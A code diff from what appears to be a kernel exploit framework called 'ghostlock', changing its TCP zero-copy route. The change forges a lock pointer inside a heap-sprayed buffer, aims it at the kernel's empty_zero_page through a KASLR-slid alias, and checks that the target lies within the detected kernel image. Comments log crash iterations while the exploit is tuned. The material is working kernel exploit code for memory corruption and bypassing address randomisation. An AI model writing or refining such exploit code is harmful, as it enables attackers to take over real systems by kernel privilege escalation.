@@ -357,21 +357,30 @@ namespace ghostlock::route::tcp_zerocopy {
                  * +0xe80 is unverifiable on this kernel; empty_zero_page's
                  * linear alias is guaranteed all-zero, so pointing the fake
                  * lock there makes the walk deterministic: trylock ok, trivial
-                 * enqueue, owner-NULL exit, init_task wake. */
+                 * enqueue, owner-NULL exit, init_task wake. pass4, crash #10:
+                 * the raw symbol_image() VA (KIMAGE_TEXT_BASE + offset =
+                 * 0xffffffc08298e000) is unmapped on this kernel — resolve
+                 * through data_alias() (the same runtime base/slide path as
+                 * W1 and the select lockzero target) and fail closed to the
+                 * spray lock when the candidate is outside the detected
+                 * image span. */
                 if (const char *lockoff = getenv("GL_TCP_LOCKOFF")) {
                     (void) lockoff;
-                    const char *vb = getenv("GL_KERNEL_VBASE");
-                    const uintptr_t zpage = vb
-                            ? static_cast<uintptr_t>(strtoull(vb, nullptr, 16)) +
-                              (ghostlock::profile::empty_zero_page() -
-                               ghostlock::kernel::KIMAGE_TEXT_BASE)
-                            : ghostlock::profile::empty_zero_page();
-                    const int32_t zc_off = 0x30 - delta * 8;
-                    if (zc_off >= 0 && zc_off + 8 <= 0x40) {
-                        support::put64(zc.data(), zc_off, zpage);
+                    const auto img_span = profile::detected_image_span();
+                    const uintptr_t zpage = profile::empty_zero_page_alias();
+                    if (!img_span.contains(zpage)) {
+                        pr_warning("tcp zc lockoff: zero=%016zx span=[%016zx,%016zx) "
+                                   "outside detected image; keeping spray lock\n",
+                                   (size_t) zpage, (size_t) img_span.lo,
+                                   (size_t) img_span.hi);
+                    } else {
+                        const int32_t zc_off = 0x30 - delta * 8;
+                        if (zc_off >= 0 && zc_off + 8 <= 0x40) {
+                            support::put64(zc.data(), zc_off, zpage);
+                        }
+                        pr_info("tcp zc lock=zpage %#zx delta=%d\n",
+                                (size_t) zpage, delta);
                     }
-                    pr_info("tcp zc lock=zpage %#zx delta=%d\n",
-                            (size_t) zpage, delta);
                 }
                 pr_info("tcp zc delta=%d win=[%#x,%#x)\n", delta,
                         delta * 8, delta * 8 + 0x40);
